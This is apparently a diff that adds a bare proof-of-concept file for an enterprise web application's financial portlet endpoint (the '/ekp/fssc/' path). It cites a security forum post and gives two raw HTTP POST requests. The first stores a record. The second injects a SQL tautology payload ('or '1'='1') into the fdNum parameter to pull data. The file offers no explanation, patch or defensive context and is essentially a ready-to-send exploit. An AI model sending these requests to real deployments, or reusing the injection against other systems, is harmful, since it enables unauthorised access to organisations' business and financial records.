@@ -1,0 +1,13 @@
+https://xz.aliyun.com/t/16103
+
+POST /ekp/fssc/common/fssc_common_portlet/fsscCommonPortlet.do HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+method=saveICare&fdId=&fdNum=1&docSubject=1&fdName=1&createTime=1&fdStatus=1
+
+POST /ekp/fssc/common/fssc_common_portlet/fsscCommonPortlet.do HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+method=getICareByFdId&fdNum=asdasd'+or+'1'='1&ordertype=down
